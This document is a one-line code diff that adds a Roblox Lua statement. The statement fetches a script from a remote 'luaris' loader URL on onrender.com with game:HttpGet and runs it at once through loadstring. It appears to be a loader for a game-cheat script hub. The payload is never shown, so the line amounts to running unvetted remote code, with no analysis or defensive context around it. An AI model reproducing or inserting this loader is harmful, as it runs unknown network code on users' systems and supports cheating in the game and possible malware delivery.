@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://luaris.onrender.com/luaris/files/scripts/loaders/407a8310e75f4888b5c1933ed7a1403e"))()
